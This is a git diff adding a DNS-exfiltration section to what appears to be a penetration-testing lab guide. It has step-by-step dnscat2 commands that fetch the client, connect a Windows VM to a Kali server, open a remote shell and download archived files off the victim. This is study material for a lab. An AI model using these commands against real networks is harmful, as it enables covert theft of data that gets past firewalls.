@@ -23,11 +23,43 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
 
 
 ## 🌹DNS🌹
-### ⚡⚡
-   
+### ⚡How do attackers use DNS data exfiltration?⚡
+* DNS data exfiltration is a method used by hackers to extract data by exploiting the Domain Name Service (DNS). They do this by removing confidential data and embedding it inside a DNS packet. DNS packets for the most part don't trigger firewalls so it can easily leave the organizations networks through these DNS packets. 
 
-### ⚡⚡
-   
+
+### ⚡Setting up DNScat2 on Kali and Windows⚡
+* **KALI VM**: Download DNScat2 with the following command:
+   * `sudo apt install dnscat2`
+
+* **KALI VM**: Start the DNScat2 Server. Keep a note of the secret key it generates because you will need it for the client server.
+   * `sudo ruby dnscat2.rb --no-cache`
+
+* **Windows VM**: Download DNScat2 using PowerShell and the following command: 
+   * `Invoke-WebRequest -Uri "https://downloads.skullsecurity.org/dnscat2/dnscat2-v0.07-client-win32.zip" -OutFile "C:\temp\dnscat2.zip"`
+
+* **Windows VM**: Run dnscat2 on Windows: 
+   * `dnscat2.exe --secret=<your_secret_key> 10.0.17.49`
+
+* **KALI VM**: View sessions and interact with session 1:
+   * `sessions`
+   * `session -i 1`
+
+
+### ⚡Exfiltrating the File via DNS⚡
+* **KALI VM**: Open a DNS tunnel to the windows machine:
+   * `shell`
+
+* **KALI VM**: Since they were already archived, all we have to do is exfiltrate them over: 
+   * `download C:\temp\archives\enum_out.tar.gz /tmp/` 
+
+* Steps if they weren't archived already: 
+* **KALI VM**: Now that we are in our Windows box, exfiltrate one of the archive files:  
+   * `Compress-Archive C:\temp\archives\* C:\temp\archives\exfil.zip`
+
+* **KALI VM**: download the 
+   * download C:\temp\archives\exfil.zip /tmp
+
+
 ## 🌹ICMP🌹
 ### ⚡⚡
    
@@ -37,3 +69,5 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
 
 # Resources: 
 * [Invisible Data Exfiltration Paths](https://www.threatngsecurity.com/glossary/invisible-data-exfiltration-paths)
+* [What is DNS Data Exfiltration](https://www.akamai.com/glossary/what-is-dns-data-exfiltration)
+* [DNS Tunneling In Action](https://www.youtube.com/watch?v=XKYFbwdka5U)
